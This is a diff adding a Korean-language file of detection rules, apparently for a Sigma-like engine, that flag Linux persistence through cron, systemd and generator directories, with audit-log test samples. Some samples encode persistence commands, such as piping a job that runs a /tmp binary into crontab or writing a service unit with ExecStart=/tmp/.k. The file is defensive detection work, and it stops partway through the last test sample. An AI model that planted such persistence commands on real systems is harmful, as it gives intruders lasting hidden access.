@@ -1,0 +1,1108 @@
+# 리눅스 지속 실행: cron/systemd/at/로그인 스크립트/ld.so.preload/PAM/udev/motd/git 훅/SSH 키
+# 직접 작성한 SelS 규칙 (공개 자료: MITRE ATT&CK, 리눅스 man 페이지). 다른 규칙 저장소를 베끼지 않음.
+area: linux
+defaults:
+  logsource: {product: linux, category: process_creation}
+  tags: []
+rules:
+- key: lnx-cron-file-write-unusual
+  title: 예약 작업(cron) 파일을 crontab·패키지 관리자가 아닌 프로그램이 수정
+  description: cron 설정 폴더나 사용자별 cron 파일을 crontab 명령·패키지 설치 도구·편집기가 아닌 프로그램이 직접 썼다. 침입자가 서버가 재시작돼도 악성 프로그램이 다시 돌도록 심는 흔한 방법이다.
+  level: medium
+  tags: [attack.persistence, attack.t1053.003]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [관리자가 셸 리다이렉트로 cron 파일을 직접 만드는 경우, 패키지 설치 스크립트(postinst)]
+  detection:
+    sel:
+      TargetFilename|startswith: [/etc/cron.d/, /etc/cron.hourly/, /etc/cron.daily/, /etc/cron.weekly/, /etc/cron.monthly/, /etc/crontab, /var/spool/cron/, /etc/anacrontab]
+    filter:
+      Image|endswith: [/crontab, /cron, /anacron, /run-parts, /logrotate, /at, /atd, /batch, /dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd,
+        /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano, /emacs, /mcedit, /sudo]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706007.001:8001): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8001 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706007.001:8001): cwd="/root"
+        type=PATH msg=audit(1764706007.001:8001): item=0 name="/etc/cron.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706007.001:8001): item=1 name="/etc/cron.d/sysupdate" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706007.001:8001):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706014.002:8002): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=441 a3=1a4 items=2 ppid=1200 pid=8002 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="python3.10" exe="/usr/bin/python3.10" key="watch"
+        type=CWD msg=audit(1764706014.002:8002): cwd="/root"
+        type=PATH msg=audit(1764706014.002:8002): item=0 name="/var/spool/cron/crontabs/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706014.002:8002): item=1 name="/var/spool/cron/crontabs/root" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706014.002:8002):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706021.003:8003): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8003 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="crontab" exe="/usr/bin/crontab" key="watch"
+        type=CWD msg=audit(1764706021.003:8003): cwd="/root"
+        type=PATH msg=audit(1764706021.003:8003): item=0 name="/var/spool/cron/crontabs/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706021.003:8003): item=1 name="/var/spool/cron/crontabs/" inode=301 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706021.003:8003): item=2 name="/var/spool/cron/crontabs/.tmp8003" inode=302 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=DELETE
+        type=PATH msg=audit(1764706021.003:8003): item=3 name="/var/spool/cron/crontabs/alice" inode=303 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706021.003:8003):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706028.004:8004): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8004 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706028.004:8004): cwd="/root"
+        type=PATH msg=audit(1764706028.004:8004): item=0 name="/etc/cron.d/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706028.004:8004): item=1 name="/etc/cron.d/certbot" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706028.004:8004):
+- key: lnx-cron-file-write-by-web-account
+  title: 웹 서버 계정이 예약 작업(cron) 파일을 씀
+  description: www-data·apache 같은 웹 서버 계정이 cron 파일을 만들거나 고쳤다. 웹 해킹 뒤 백도어를 주기적으로 다시 실행하도록 심는 전형적인 단계다.
+  level: high
+  tags: [attack.persistence, attack.t1053.003, attack.t1505.003]
+  logsource: {product: linux, category: file_event}
+  detection:
+    sel:
+      TargetFilename|startswith: [/etc/cron.d/, /etc/cron.hourly/, /etc/cron.daily/, /etc/cron.weekly/, /etc/cron.monthly/, /etc/crontab, /var/spool/cron/, /etc/anacrontab]
+      User: ['33', '48', www-data, apache, nginx, httpd, lighttpd]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706035.005:8005): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8005 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="crontab" exe="/usr/bin/crontab" key="watch"
+        type=CWD msg=audit(1764706035.005:8005): cwd="/var/www/html"
+        type=PATH msg=audit(1764706035.005:8005): item=0 name="/var/spool/cron/crontabs/" inode=300 dev=08:01 mode=040755 ouid=33 ogid=33 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706035.005:8005): item=1 name="/var/spool/cron/crontabs/" inode=301 dev=08:01 mode=040755 ouid=33 ogid=33 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706035.005:8005): item=2 name="/var/spool/cron/crontabs/.tmp8005" inode=302 dev=08:01 mode=0100644 ouid=33 ogid=33 rdev=00:00 nametype=DELETE
+        type=PATH msg=audit(1764706035.005:8005): item=3 name="/var/spool/cron/crontabs/www-data" inode=303 dev=08:01 mode=0100644 ouid=33 ogid=33 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706035.005:8005):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706042.006:8006): arch=c000003e syscall=82 success=yes exit=0 a0=7ffd1a2b a1=7ffd1a3b a2=0 a3=0 items=4 ppid=1200 pid=8006 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=4 comm="crontab" exe="/usr/bin/crontab" key="watch"
+        type=CWD msg=audit(1764706042.006:8006): cwd="/root"
+        type=PATH msg=audit(1764706042.006:8006): item=0 name="/var/spool/cron/crontabs/" inode=300 dev=08:01 mode=040755 ouid=1000 ogid=1000 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706042.006:8006): item=1 name="/var/spool/cron/crontabs/" inode=301 dev=08:01 mode=040755 ouid=1000 ogid=1000 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706042.006:8006): item=2 name="/var/spool/cron/crontabs/.tmp8006" inode=302 dev=08:01 mode=0100644 ouid=1000 ogid=1000 rdev=00:00 nametype=DELETE
+        type=PATH msg=audit(1764706042.006:8006): item=3 name="/var/spool/cron/crontabs/alice" inode=303 dev=08:01 mode=0100644 ouid=1000 ogid=1000 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706042.006:8006):
+- key: lnx-crontab-pipe-install
+  title: 다른 명령의 출력을 crontab 으로 바로 등록
+  description: echo·curl 등의 출력을 파이프로 crontab - 에 넘겨 예약 작업을 통째로 바꿨다. 편집기 없이 한 줄로 지속 실행을 심을 때 쓰는 방식이다.
+  level: high
+  tags: [attack.persistence, attack.t1053.003]
+  falsepositives: [설치 스크립트가 crontab 을 한 줄로 등록하는 경우]
+  detection:
+    sel:
+      CommandLine|contains: ['| crontab -', '|crontab -', '| crontab /dev/stdin', '|crontab /dev/stdin']
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706049.007:8007): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8007 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706049.007:8007): argc=3 a0="sh" a1="-c" a2=2863726F6E746162202D6C3B206563686F20272A2F35202A202A202A202A202F746D702F2E782729207C2063726F6E746162202D
+        type=CWD msg=audit(1764706049.007:8007): cwd="/root"
+        type=PATH msg=audit(1764706049.007:8007): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706049.007:8007):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/sh -c echo ''* * * * * /var/tmp/upd'' | crontab -'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706056.008:8008): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8008 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706056.008:8008): argc=3 a0="sh" a1="-c" a2=63726F6E746162202D6C203E202F6261636B75702F63726F6E7461622D726F6F742E747874
+        type=CWD msg=audit(1764706056.008:8008): cwd="/root"
+        type=PATH msg=audit(1764706056.008:8008): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706056.008:8008):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/crontab -l -u backup'}
+- key: lnx-crontab-load-from-tmp
+  title: 임시 폴더의 파일로 crontab 등록
+  description: crontab 명령에 /tmp 같은 임시 폴더의 파일을 넘겨 예약 작업을 등록했다. 정상 관리 작업은 보통 crontab -e 를 쓰며, 내려받은 설정을 그대로 넣는 것은 침입 흔적인 경우가 많다.
+  level: medium
+  tags: [attack.persistence, attack.t1053.003]
+  detection:
+    sel:
+      Image|endswith: /crontab
+      CommandLine|contains: [/tmp/, /dev/shm/, /var/tmp/]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706063.009:8009): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8009 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="crontab" exe="/usr/bin/crontab" key="exec"
+        type=EXECVE msg=audit(1764706063.009:8009): argc=2 a0="crontab" a1="/tmp/.c"
+        type=CWD msg=audit(1764706063.009:8009): cwd="/root"
+        type=PATH msg=audit(1764706063.009:8009): item=0 name="/usr/bin/crontab" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706063.009:8009):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/crontab /dev/shm/cr.txt'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706070.010:8010): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8010 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="crontab" exe="/usr/bin/crontab" key="exec"
+        type=EXECVE msg=audit(1764706070.010:8010): argc=2 a0="crontab" a1="-e"
+        type=CWD msg=audit(1764706070.010:8010): cwd="/root"
+        type=PATH msg=audit(1764706070.010:8010): item=0 name="/usr/bin/crontab" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706070.010:8010):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706077.011:8011): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8011 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="crontab" exe="/usr/bin/crontab" key="exec"
+        type=EXECVE msg=audit(1764706077.011:8011): argc=4 a0="crontab" a1="-l" a2="-u" a3="backup"
+        type=CWD msg=audit(1764706077.011:8011): cwd="/root"
+        type=PATH msg=audit(1764706077.011:8011): item=0 name="/usr/bin/crontab" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706077.011:8011):
+- key: lnx-systemd-unit-write-unusual
+  title: systemd 서비스 파일을 패키지 관리자가 아닌 프로그램이 만듦
+  description: systemd 서비스(.service)·타이머(.timer) 파일을 패키지 설치 도구·systemctl·편집기가 아닌 프로그램이 썼다. 부팅할 때마다 악성 프로그램을 띄우도록 서비스로 등록하는 수법이다.
+  level: medium
+  tags: [attack.persistence, attack.t1543.002, attack.t1053.006]
+  logsource: {product: linux, category: file_event}
+  falsepositives: [배포 도구(Ansible 등)가 서비스 파일을 만드는 경우]
+  detection:
+    sel:
+      TargetFilename|startswith: [/etc/systemd/system/, /lib/systemd/system/, /usr/lib/systemd/system/, /run/systemd/system/, /usr/local/lib/systemd/system/]
+      TargetFilename|endswith: [.service, .timer, .socket, .path]
+    filter:
+      Image|endswith: [/systemctl, /systemd, /systemd-sysv-generator, /deb-systemd-helper, /dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd,
+        /microdnf, /pacman, /vim, /vi, /vim.basic, /vim.tiny, /nvim, /nano, /emacs, /mcedit, /sudo]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706084.012:8012): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8012 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706084.012:8012): cwd="/root"
+        type=PATH msg=audit(1764706084.012:8012): item=0 name="/etc/systemd/system/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706084.012:8012): item=1 name="/etc/systemd/system/dbus-update.service" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706084.012:8012):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706091.013:8013): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8013 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="curl" exe="/usr/bin/curl" key="watch"
+        type=CWD msg=audit(1764706091.013:8013): cwd="/root"
+        type=PATH msg=audit(1764706091.013:8013): item=0 name="/etc/systemd/system/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706091.013:8013): item=1 name="/etc/systemd/system/kworker.timer" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706091.013:8013):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706098.014:8014): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8014 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706098.014:8014): cwd="/root"
+        type=PATH msg=audit(1764706098.014:8014): item=0 name="/lib/systemd/system/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706098.014:8014): item=1 name="/lib/systemd/system/nginx.service" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706098.014:8014):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706105.015:8015): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8015 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="vim.basic" exe="/usr/bin/vim.basic" key="watch"
+        type=CWD msg=audit(1764706105.015:8015): cwd="/root"
+        type=PATH msg=audit(1764706105.015:8015): item=0 name="/etc/systemd/system/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706105.015:8015): item=1 name="/etc/systemd/system/app.service" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706105.015:8015):
+- key: lnx-systemd-user-unit-write
+  title: 사용자 systemd 서비스 파일 생성
+  description: 사용자 홈의 ~/.config/systemd/user 아래에 서비스·타이머 파일이 생겼다. root 권한 없이도 로그인할 때마다 프로그램을 실행시키는 지속 실행 방법이다.
+  level: medium
+  tags: [attack.persistence, attack.t1543.002]
+  logsource: {product: linux, category: file_event}
+  detection:
+    sel:
+      TargetFilename|contains: /.config/systemd/user/
+      TargetFilename|endswith: [.service, .timer]
+    filter:
+      Image|endswith: [/systemctl, /dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706112.016:8016): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8016 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706112.016:8016): cwd="/root"
+        type=PATH msg=audit(1764706112.016:8016): item=0 name="/home/alice/.config/systemd/user/" inode=300 dev=08:01 mode=040755 ouid=1000 ogid=1000 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706112.016:8016): item=1 name="/home/alice/.config/systemd/user/sync-agent.service" inode=301 dev=08:01 mode=0100644 ouid=1000 ogid=1000 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706112.016:8016):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706119.017:8017): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8017 auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="watch"
+        type=CWD msg=audit(1764706119.017:8017): cwd="/root"
+        type=PATH msg=audit(1764706119.017:8017): item=0 name="/home/alice/.config/systemd/user/default.target.wants/" inode=300 dev=08:01 mode=040755 ouid=1000 ogid=1000 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706119.017:8017): item=1 name="/home/alice/.config/systemd/user/default.target.wants/pipewire.service" inode=301 dev=08:01 mode=0100644 ouid=1000 ogid=1000 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706119.017:8017):
+- key: lnx-systemd-unit-execstart-tmp
+  title: 임시 폴더 프로그램을 실행하는 서비스 설정을 셸로 작성
+  description: echo·printf 로 ExecStart= 줄을 쓰면서 /tmp, /dev/shm 같은 임시 폴더의 프로그램을 지정했다. 서비스로 위장해 내려받은 악성 파일을 계속 실행하려는 것이다.
+  level: high
+  tags: [attack.persistence, attack.t1543.002]
+  detection:
+    sel: {CommandLine|contains: ExecStart=}
+    sel_tmp:
+      CommandLine|contains: [ExecStart=/tmp/, ExecStart=/dev/shm/, ExecStart=/var/tmp/, ExecStart=/bin/sh -c, ExecStart=/bin/bash -c]
+    condition: sel and sel_tmp
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706126.018:8018): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8018 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706126.018:8018): argc=3 a0="sh" a1="-c" a2=7072696E746620275B536572766963655D5C6E4578656353746172743D2F746D702F2E6B5C6E27203E202F6574632F73797374656D642F73797374656D2F6B2E73657276696365
+        type=CWD msg=audit(1764706126.018:8018): cwd="/root"
+        type=PATH msg=audit(1764706126.018:8018): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706126.018:8018):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706133.019:8019): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8019 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706133.019:8019): argc=3 a0="sh" a1="-c" a2=6563686F204578656353746172743D2F7573722F6C6F63616C2F62696E2F617070203E3E202F6574632F73797374656D642F73797374656D2F6170702E73657276696365
+        type=CWD msg=audit(1764706133.019:8019): cwd="/root"
+        type=PATH msg=audit(1764706133.019:8019): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706133.019:8019):
+- key: lnx-systemctl-link-unit-from-tmp
+  title: 임시 폴더의 서비스 파일을 systemctl 로 등록
+  description: systemctl link/enable 에 /tmp 같은 임시 폴더의 서비스 파일 경로를 넘겼다. 정상 서비스 파일은 /etc/systemd 나 /lib/systemd 에 있다.
+  level: high
+  tags: [attack.persistence, attack.t1543.002]
+  detection:
+    sel:
+      Image|endswith: /systemctl
+      CommandLine|contains: [' link ', ' enable ', ' start ']
+    sel_tmp:
+      CommandLine|contains: [/tmp/, /dev/shm/, /var/tmp/]
+    condition: sel and sel_tmp
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706140.020:8020): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8020 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706140.020:8020): argc=3 a0="systemctl" a1="link" a2="/tmp/net.service"
+        type=CWD msg=audit(1764706140.020:8020): cwd="/root"
+        type=PATH msg=audit(1764706140.020:8020): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706140.020:8020):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/systemctl enable /dev/shm/x.service'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706147.021:8021): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8021 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706147.021:8021): argc=3 a0="systemctl" a1="enable" a2="nginx"
+        type=CWD msg=audit(1764706147.021:8021): cwd="/root"
+        type=PATH msg=audit(1764706147.021:8021): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706147.021:8021):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706154.022:8022): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8022 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemctl" exe="/usr/bin/systemctl" key="exec"
+        type=EXECVE msg=audit(1764706154.022:8022): argc=3 a0="systemctl" a1="start" a2="systemd-tmpfiles-clean.timer"
+        type=CWD msg=audit(1764706154.022:8022): cwd="/root"
+        type=PATH msg=audit(1764706154.022:8022): item=0 name="/usr/bin/systemctl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706154.022:8022):
+- key: lnx-systemd-generator-write
+  title: systemd 생성기(generator) 폴더에 파일 생성
+  description: 부팅 초기에 실행되는 systemd generator 폴더에 패키지 관리자가 아닌 프로그램이 파일을 넣었다. 매우 드문 위치라 지속 실행 백도어일 가능성이 높다.
+  level: high
+  tags: [attack.persistence, attack.t1543.002]
+  logsource: {product: linux, category: file_event}
+  detection:
+    sel:
+      TargetFilename|startswith: [/etc/systemd/system-generators/, /usr/local/lib/systemd/system-generators/, /lib/systemd/system-generators/, /usr/lib/systemd/system-generators/, /run/systemd/system-generators/]
+    filter:
+      Image|endswith: [/dpkg, /rpm, /apt, /apt-get, /yum, /dnf, /zypper, /unattended-upgrade, /packagekitd, /snapd, /microdnf, /pacman]
+    condition: sel and not filter
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706161.023:8023): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8023 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" key="watch"
+        type=CWD msg=audit(1764706161.023:8023): cwd="/root"
+        type=PATH msg=audit(1764706161.023:8023): item=0 name="/etc/systemd/system-generators/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
+        type=PATH msg=audit(1764706161.023:8023): item=1 name="/etc/systemd/system-generators/net-gen" inode=301 dev=08:01 mode=0100644 ouid=0 ogid=0 rdev=00:00 nametype=CREATE
+        type=EOE msg=audit(1764706161.023:8023):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706168.024:8024): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=7ffd1a2b a2=241 a3=1a4 items=2 ppid=1200 pid=8024 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dpkg" exe="/usr/bin/dpkg" key="watch"
+        type=CWD msg=audit(1764706168.024:8024): cwd="/root"
+        type=PATH msg=audit(1764706168.024:8024): item=0 name="/lib/systemd/system-generators/" inode=300 dev=08:01 mode=040755 ouid=0 ogid=0 rdev=00:00 nametype=PARENT
